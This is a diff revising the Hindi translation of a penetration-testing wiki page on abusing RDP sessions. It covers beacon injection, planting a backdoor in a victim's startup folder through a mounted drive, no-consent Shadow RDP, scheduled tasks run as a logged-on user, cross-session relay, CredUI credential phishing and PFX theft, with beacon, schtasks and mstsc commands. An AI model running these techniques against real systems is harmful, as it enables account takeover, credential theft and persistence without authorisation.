@@ -1,12 +1,12 @@
-# RDP Sessions Abuse
+# <span class="translation-source-anchor" id="rdp-sessions-abuse"></span>RDP सत्रों का दुरुपयोग
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## RDP Process Injection
+## <span class="translation-source-anchor" id="rdp-process-injection"></span>RDP प्रक्रिया में कोड प्रविष्ट करना
 
-यदि **external group** के पास मौजूदा domain के किसी **computer** का **RDP access** है, तो उस computer से समझौता करने वाला attacker, group के किसी सदस्य के connect होने का इंतज़ार कर सकता है।
+यदि **बाहरी समूह** को वर्तमान डोमेन के किसी **कंप्यूटर** पर **RDP पहुँच** प्राप्त है, तो उस कंप्यूटर से समझौता करने वाला हमलावर समूह के किसी सदस्य के कनेक्ट होने की प्रतीक्षा कर सकता है।
 
-User के RDP के ज़रिए connect होने पर, **attacker उस user के session में pivot कर सकता है** और external domain में user की permissions का दुरुपयोग कर सकता है।
+उपयोगकर्ता के RDP के माध्यम से कनेक्ट हो जाने पर, **हमलावर उस उपयोगकर्ता के सत्र में जा सकता है** और बाहरी डोमेन में उपयोगकर्ता की अनुमतियों का दुरुपयोग कर सकता है।
 
 ```bash
 # Supposing the group "External Users" has RDP access in the current domain
@@ -32,19 +32,19 @@ beacon> inject 4960 x64 tcp-local
 ## From that beacon you can just run powerview modules interacting with the external domain as that user
 ```
 
-दूसरे tools से sessions **steal करने के अन्य तरीके** [**इस page पर देखें।**](../../network-services-pentesting/pentesting-rdp.md#session-stealing)
+[**इस पृष्ठ पर**](../../network-services-pentesting/pentesting-rdp.md#session-stealing) **अन्य टूल से सत्र चुराने के दूसरे तरीके देखें**।
 
-## Cross-Session Authentication Relay
+## <span class="translation-source-anchor" id="cross-session-authentication-relay"></span>क्रॉस-सेशन प्रमाणीकरण रिले
 
-किसी अन्य domain user का **active console या RDP session** भी एक संभावित lead है, जब उसी host पर आपके पास lower-privileged shell हो। DCOM cross-session activation उस interactive session में किसी उपयुक्त COM server से authenticate करवा सकता है, और RemotePotato0 या KrbRelay जैसे tools उस authentication को capture या relay कर सकते हैं। लॉग-इन user का domain administrator होना ज़रूरी नहीं है: directory का सीमित अधिकार, जैसे gMSA managed password पढ़ने की permission, आगे pivot करने के लिए पर्याप्त हो सकती है।<sup>[[6]](#references)[[7]](#references)[[9]](#references)</sup>
+जब आपके पास उसी होस्ट पर कम विशेषाधिकार वाला शेल हो, तो किसी अन्य डोमेन उपयोगकर्ता का **सक्रिय कंसोल या RDP सत्र** भी आगे बढ़ने का एक सुराग है। DCOM क्रॉस-सेशन एक्टिवेशन उस इंटरैक्टिव सत्र में उपयुक्त COM सर्वर से प्रमाणीकरण करवा सकता है, और RemotePotato0 या KrbRelay जैसे टूल उस प्रमाणीकरण को कैप्चर या रिले कर सकते हैं। लॉग-इन उपयोगकर्ता का डोमेन एडमिनिस्ट्रेटर होना आवश्यक नहीं है: सीमित दायरे का कोई डायरेक्टरी अधिकार, जैसे gMSA प्रबंधित पासवर्ड पढ़ने की अनुमति, आगे बढ़ने के लिए पर्याप्त हो सकती है।<sup>[[6]](#references)[[7]](#references)[[9]](#references)</sup>
 
-`query user`, `qwinsta`, या मौजूदा winPEAS session inventory से session ID और identity की शुरुआत में जाँच करें। इन्हें relay path का प्रमाण नहीं, बल्कि **संभावित विकल्प** मानें। COM class, उसके impersonation और authentication levels, session accessibility, firewall/OXID routing, target protocol protections, और लॉग-इन principal के प्रभावी अधिकार—ये सभी मायने रखते हैं। KrbRelay cross-session LDAP, HTTP, SMB, और NTLM के उदाहरण दर्ज करता है, लेकिन ये रास्ते version और configuration पर निर्भर करते हैं। LDAP channel binding भी target-side relay barrier है। खास तौर पर, RemotePotato0 project के अनुसार उसका मूल RPC-to-LDAP exploit scenario 2022 में ठीक कर दिया गया था; केवल कोई session दिखने से LDAP relay सफल होने का निष्कर्ष न निकालें।<sup>[[6]](#references)[[7]](#references)[[8]](#references)[[10]](#references)</sup>
+सत्र ID और पहचान `query user`, `qwinsta`, या मौजूदा winPEAS सत्र सूची से प्राप्त करें। इन्हें रिले पथ का प्रमाण नहीं, बल्कि **संभावित विकल्प** मानें। COM क्लास, उसके प्रतिरूपण और प्रमाणीकरण स्तर, सत्र तक पहुँच, फ़ायरवॉल/OXID रूटिंग, लक्ष्य प्रोटोकॉल की सुरक्षा और लॉग-इन प्रिंसिपल के प्रभावी अधिकार—ये सभी मायने रखते हैं। KrbRelay में क्रॉस-सेशन LDAP, HTTP, SMB और NTLM के उदाहरण दिए गए हैं, लेकिन ये पथ संस्करण और कॉन्फ़िगरेशन पर निर्भर करते हैं। LDAP चैनल बाइंडिंग लक्ष्य-पक्ष की रिले रोकने वाली एक और बाधा है। विशेष रूप से, RemotePotato0 प्रोजेक्ट बताता है कि उसका मूल RPC-to-LDAP एक्सप्लॉइट परिदृश्य 2022 में ठीक कर दिया गया था; केवल दिखाई देने वाले सत्र के आधार पर LDAP रिले की सफलता का अनुमान न लगाएँ।<sup>[[6]](#references)[[7]](#references)[[8]](#references)[[10]](#references)</sup>
 
 ## RDPInception
 
-अगर कोई user **RDP के ज़रिए ऐसी machine में access करता है** जहाँ एक **attacker** उसका **इंतज़ार कर रहा हो**, तो attacker **user के RDP session में beacon inject** कर पाएगा। अगर **victim ने RDP से access करते समय अपनी drive mount की हो**, तो **attacker उस तक पहुँच सकता है**।
+यदि कोई उपयोगकर्ता **RDP के माध्यम से किसी मशीन में लॉग इन करता है** , जहाँ एक **हमलावर** उसके लिए **इंतज़ार कर रहा हो** , तो हमलावर **उपयोगकर्ता के RDP सत्र में बीकन इंजेक्ट कर सकता है** , और यदि RDP से पहुँचते समय **पीड़ित ने अपनी ड्राइव माउंट की हो** , तो **हमलावर उस तक पहुँच सकता है**।
 
-ऐसी स्थिति में, **statup folder** में **backdoor** लिखकर आप सीधे **victim के मूल computer को compromise** कर सकते हैं।
+इस मामले में, आप बस **हैक** करके **पीड़ित के** **मूल कंप्यूटर** पर **बैकडोर** को **स्टार्टअप फ़ोल्डर** में लिख सकते हैं।
 
 ```bash
 # Wait til someone logs in:
@@ -78,23 +78,23 @@ beacon> cd \\tsclient\c\Users\<username>\AppData\Roaming\Microsoft\Windows\Start
 beacon> upload C:\Payloads\pivot.exe
 ```
 
-## Shadow RDP
+## <span class="translation-source-anchor" id="shadow-rdp"></span>शैडो RDP
 
-अगर आप ऐसे host पर **local admin** हैं जहाँ victim का पहले से **active RDP session** है, तो आप **password चुराए या LSASS dump किए बिना उस desktop को देख या control कर सकते हैं**।<sup>[[1]](#references)</sup>
+यदि आप ऐसे होस्ट पर **स्थानीय एडमिन** हैं जहाँ पीड़ित का **सक्रिय RDP सत्र** पहले से है, तो आप **पासवर्ड चुराए या LSASS डंप किए बिना उस डेस्कटॉप को देख या नियंत्रित** कर सकते हैं।<sup>[[1]](#references)</sup>
 
-यह <sup>[[2]](#references)</sup><sup>[[3]](#references)</sup> में संग्रहीत **Remote Desktop Services shadowing** policy पर निर्भर करता है:
+यह यहाँ संग्रहीत **Remote Desktop Services शैडोइंग** नीति पर निर्भर करता है:<sup>[[2]](#references)</sup><sup>[[3]](#references)</sup>
 
 ```text
 HKLM\Software\Policies\Microsoft\Windows NT\Terminal Services\Shadow
 ```
 
-Interesting मान:
+महत्वपूर्ण मान:
 
-- `0`: अक्षम
+- `0`: Disabled
 - `1`: `EnableInputNotify` (नियंत्रण, उपयोगकर्ता की स्वीकृति आवश्यक)
 - `2`: `EnableInputNoNotify` (नियंत्रण, **उपयोगकर्ता की स्वीकृति आवश्यक नहीं**)
-- `3`: `EnableNoInputNotify` (केवल देखने की सुविधा, उपयोगकर्ता की स्वीकृति आवश्यक)
-- `4`: `EnableNoInputNoNotify` (केवल देखने की सुविधा, **उपयोगकर्ता की स्वीकृति आवश्यक नहीं**)
+- `3`: `EnableNoInputNotify` (केवल देखने की अनुमति, उपयोगकर्ता की स्वीकृति आवश्यक)
+- `4`: `EnableNoInputNoNotify` (केवल देखने की अनुमति, **उपयोगकर्ता की स्वीकृति आवश्यक नहीं**)
 
 ```cmd
 :: Check the policy
@@ -108,55 +108,55 @@ quser /server:<HOST>
 mstsc /v:<HOST> /shadow:<SESSION_ID> /control /noconsentprompt /prompt
 ```
 
-यह खास तौर पर तब उपयोगी होता है, जब RDP के ज़रिए जुड़े किसी privileged user ने unlocked desktop, KeePass session, MMC console, browser session या admin shell खुला छोड़ दिया हो।
+यह विशेष रूप से तब उपयोगी होता है, जब RDP से जुड़े किसी विशेषाधिकार प्राप्त उपयोगकर्ता ने अनलॉक किया हुआ डेस्कटॉप, KeePass सत्र, MMC कंसोल, ब्राउज़र सत्र या एडमिन शेल खुला छोड़ दिया हो।
 
-## Logged-On User के रूप में Scheduled Tasks
+## <span class="translation-source-anchor" id="scheduled-tasks-as-logged-on-user"></span>लॉग-ऑन उपयोगकर्ता के रूप में शेड्यूल किए गए कार्य
 
-अगर आप **local admin** हैं और target user **वर्तमान में logged on** है, तो Task Scheduler उस user के **बिना password के** code शुरू कर सकता है।<sup>[[1]](#references)</sup><sup>[[4]](#references)</sup>
+यदि आप **स्थानीय एडमिन** हैं और लक्षित उपयोगकर्ता **वर्तमान में लॉग-ऑन** है, तो Task Scheduler उस उपयोगकर्ता के रूप में **उसका पासवर्ड जाने बिना कोड चला सकता है**।<sup>[[1]](#references)</sup><sup>[[4]](#references)</sup>
 
-इससे victim का मौजूदा logon session एक execution primitive बन जाता है:
+इससे पीड़ित का मौजूदा लॉग-ऑन सत्र कोड चलाने के साधन में बदल जाता है:
 
 ```cmd
 schtasks /create /S <HOST> /RU "<DOMAIN\\user>" /SC ONCE /ST 00:00 /TN "Updater" /TR "cmd.exe /c whoami > C:\\Windows\\Temp\\whoami.txt"
 schtasks /run /S <HOST> /TN "Updater"
 ```
 
-नोट्स:
+Notes:
 
-- यदि उपयोगकर्ता **लॉग ऑन नहीं है**, तो Windows को आमतौर पर ऐसा task बनाने के लिए password की आवश्यकता होती है जो उस उपयोगकर्ता के रूप में चलता हो।
-- यदि उपयोगकर्ता **लॉग ऑन है**, तो task मौजूदा logon context का फिर से उपयोग कर सकता है।
-- यह LSASS को छुए बिना victim session के अंदर GUI actions करने या binaries launch करने का एक व्यावहारिक तरीका है।
+- यदि उपयोगकर्ता **लॉग-ऑन नहीं है**, तो Windows को आम तौर पर उसके रूप में चलने वाला कार्य बनाने के लिए पासवर्ड की आवश्यकता होती है।
+- यदि उपयोगकर्ता **लॉग-ऑन है**, तो कार्य मौजूदा लॉग-ऑन संदर्भ का पुनः उपयोग कर सकता है।
+- पीड़ित के सत्र में GUI क्रियाएँ करने या बाइनरी चलाने का यह एक व्यावहारिक तरीका है, जिसमें LSASS को छूने की आवश्यकता नहीं होती।
 
-## Victim Session से CredUI Prompt का दुरुपयोग
+## <span class="translation-source-anchor" id="credui-prompt-abuse-from-the-victim-session"></span>पीड़ित के सत्र से CredUI प्रॉम्प्ट का दुरुपयोग
 
-जब आप **victim के interactive desktop के अंदर** execute कर सकते हैं (उदाहरण के लिए, **Shadow RDP** के ज़रिए या **उस उपयोगकर्ता के रूप में चल रहे scheduled task** के ज़रिए), तो CredUI APIs का उपयोग करके एक **असली Windows credential prompt** दिखा सकते हैं और victim द्वारा दर्ज किए गए credentials हासिल कर सकते हैं।<sup>[[1]](#references)</sup>
+एक बार जब आप **पीड़ित के इंटरैक्टिव डेस्कटॉप के भीतर** कोड चला सकते हैं (उदाहरण के लिए **Shadow RDP** या **उस उपयोगकर्ता के रूप में चल रहे शेड्यूल किए गए कार्य** के ज़रिए), तो आप CredUI API का उपयोग करके **एक वास्तविक Windows क्रेडेंशियल प्रॉम्प्ट** दिखा सकते हैं और पीड़ित द्वारा दर्ज किए गए क्रेडेंशियल हासिल कर सकते हैं।<sup>[[1]](#references)</sup>
 
-संबंधित APIs:
+संबंधित API:
 
 - `CredUIPromptForWindowsCredentials`
 - `CredUnPackAuthenticationBuffer`
 
-सामान्य प्रक्रिया:
+आम तौर पर यह क्रम होता है:
 
-1. Victim session में एक binary चलाएँ।
-2. ऐसा domain-authentication prompt दिखाएँ जो मौजूदा domain की branding से मेल खाता हो।
-3. लौटाए गए auth buffer को unpack करें।
-4. दिए गए credentials validate करें और वैकल्पिक रूप से, valid credentials दर्ज किए जाने तक prompt दिखाते रहें।
+1. पीड़ित के सत्र में एक बाइनरी चलाएँ।
+2. ऐसा डोमेन-प्रमाणीकरण प्रॉम्प्ट दिखाएँ जो मौजूदा डोमेन की ब्रांडिंग से मेल खाता हो।
+3. लौटाए गए प्रमाणीकरण बफ़र को अनपैक करें।
+4. दिए गए क्रेडेंशियल की पुष्टि करें और चाहें तो तब तक प्रॉम्प्ट दिखाते रहें, जब तक मान्य क्रेडेंशियल दर्ज न किए जाएँ।
 
-यह **on-host phishing** के लिए उपयोगी है, क्योंकि prompt किसी नकली HTML form के बजाय standard Windows APIs द्वारा render किया जाता है।
+यह **होस्ट पर फ़िशिंग** के लिए उपयोगी है, क्योंकि प्रॉम्प्ट नकली HTML फ़ॉर्म के बजाय मानक Windows API द्वारा दिखाया जाता है।
 
-## Victim के Context में PFX का अनुरोध करना
+## <span class="translation-source-anchor" id="requesting-a-pfx-in-the-victim-context"></span>पीड़ित के संदर्भ में PFX का अनुरोध करना
 
-**scheduled-task-as-user** primitive का उपयोग **लॉग ऑन victim के रूप में certificate/PFX का अनुरोध करने** के लिए भी किया जा सकता है। बाद में उस certificate का उपयोग उस उपयोगकर्ता के रूप में **AD authentication** के लिए किया जा सकता है, जिससे password चुराने की ज़रूरत नहीं पड़ती।<sup>[[1]](#references)</sup><sup>[[5]](#references)</sup>
+इसी **उपयोगकर्ता के रूप में शेड्यूल किए गए कार्य** वाले तरीके से **लॉग-ऑन पीड़ित के रूप में प्रमाणपत्र/PFX** का अनुरोध किया जा सकता है। बाद में उस प्रमाणपत्र का उपयोग उस उपयोगकर्ता के रूप में **AD प्रमाणीकरण** के लिए किया जा सकता है, जिससे पासवर्ड चुराने की बिल्कुल आवश्यकता नहीं रहती।<sup>[[1]](#references)</sup><sup>[[5]](#references)</sup>
 
-उच्च-स्तरीय प्रक्रिया:
+उच्च-स्तरीय प्रवाह:
 
-1. ऐसे host पर **local admin** access हासिल करें जहाँ victim लॉग ऑन है।
-2. **scheduled task** का उपयोग करके victim के रूप में enrollment/export logic चलाएँ।
-3. इससे प्राप्त **PFX** export करें।
-4. PKINIT / certificate-based AD authentication के लिए PFX का उपयोग करें।
+1. ऐसे होस्ट पर **स्थानीय एडमिन** अधिकार प्राप्त करें जहाँ पीड़ित लॉग-ऑन हो।
+2. **शेड्यूल किए गए कार्य** का उपयोग करके पीड़ित के रूप में नामांकन/निर्यात प्रक्रिया चलाएँ।
+3. परिणामस्वरूप **PFX** निर्यात करें।
+4. PKINIT / प्रमाणपत्र-आधारित AD प्रमाणीकरण के लिए PFX का उपयोग करें।
 
-आगे के दुरुपयोग के लिए AD CS पेज देखें:
+आगे के दुरुपयोग के तरीकों के लिए AD CS पेज देखें:
 
 {{#ref}}
 ad-certificates/account-persistence.md
@@ -164,15 +164,15 @@ ad-certificates/account-persistence.md
 
 ## <span class="translation-source-anchor" id="references"></span>संदर्भ
 
-- [1] [SensePost - tiering models के साथ flat networks से locked-up domains तक](https://sensepost.com/blog/2026/from-flat-networks-to-locked-up-domains-with-tiering-models/)
-- [2] [Microsoft Learn – `mstsc` shadow-session विकल्प](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/mstsc)
-- [3] [NetExec - Shadow RDP plugin PR #465](https://github.com/Pennyw0rth/NetExec/pull/465)
-- [4] [NetExec - schtask_as module](https://github.com/Pennyw0rth/NetExec/blob/main/nxc/modules/schtask_as.py)
-- [5] [NetExec - scheduled task के ज़रिए PFX का अनुरोध करने वाला PR #908](https://github.com/Pennyw0rth/NetExec/pull/908)
-- [6] [RemotePotato0 - cross-session DCOM activation और मौजूदा सीमाएँ](https://github.com/antonioCoco/RemotePotato0)
-- [7] [KrbRelay - cross-session relay के उदाहरण और CLSID की आवश्यकताएँ](https://github.com/cube0x0/KrbRelay)
-- [8] [Microsoft - query session command](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/query-session)
-- [9] [Microsoft - ms-DS-GroupMSAMembership attribute](https://learn.microsoft.com/en-us/windows/win32/adschema/a-msds-groupmsamembership)
-- [10] [Microsoft - LDAP channel binding और relay protection](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/ldap-channel-binding)
+- [1] [SensePost - फ़्लैट नेटवर्क से टियरिंग मॉडल के साथ लॉक किए गए डोमेन तक](https://sensepost.com/blog/2026/from-flat-networks-to-locked-up-domains-with-tiering-models/)
+- [2] [Microsoft Learn – `mstsc` शैडो-सेशन विकल्प](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/mstsc)
+- [3] [NetExec - Shadow RDP प्लगइन PR #465](https://github.com/Pennyw0rth/NetExec/pull/465)
+- [4] [NetExec - schtask_as मॉड्यूल](https://github.com/Pennyw0rth/NetExec/blob/main/nxc/modules/schtask_as.py)
+- [5] [NetExec - शेड्यूल किए गए टास्क के ज़रिए PFX का अनुरोध PR #908](https://github.com/Pennyw0rth/NetExec/pull/908)
+- [6] [RemotePotato0 - क्रॉस-सेशन DCOM सक्रियण और मौजूदा सीमाएँ](https://github.com/antonioCoco/RemotePotato0)
+- [7] [KrbRelay - क्रॉस-सेशन रिले उदाहरण और CLSID की ज़रूरतें](https://github.com/cube0x0/KrbRelay)
+- [8] [Microsoft - query session कमांड](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/query-session)
+- [9] [Microsoft - ms-DS-GroupMSAMembership एट्रिब्यूट](https://learn.microsoft.com/en-us/windows/win32/adschema/a-msds-groupmsamembership)
+- [10] [Microsoft - LDAP चैनल बाइंडिंग और रिले सुरक्षा](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/ldap-channel-binding)
 
 {{#include ../../banners/hacktricks-training.md}}
